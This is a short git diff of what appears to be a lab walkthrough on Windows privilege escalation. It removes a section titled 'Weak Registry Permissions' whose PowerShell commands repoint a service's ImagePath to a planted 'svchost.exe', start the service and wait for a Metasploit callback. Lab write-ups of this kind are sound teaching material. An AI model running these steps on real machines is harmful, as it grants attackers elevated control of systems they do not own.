@@ -97,14 +97,6 @@ You should see something like this:<br>
 ***
 
 ### Exploit 1 - Weak Registry Permissions
-Repoint the registry key directly to your existing exe<br>
-```
-sc.exe qc RegSvc
-Set-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Services\RegSvc" -Name "ImagePath" -Value "C:\Users\champuser\svchost.exe"
-sc.exe start RegSvc
-```
-(We are using the full "sc.exe" instead of just "sc" because Windows interprets that as "Set-Content" which was the biggest headache to figure out)<br>
-Watch Metasploit listener for a callback.<br>
 
 ***
 
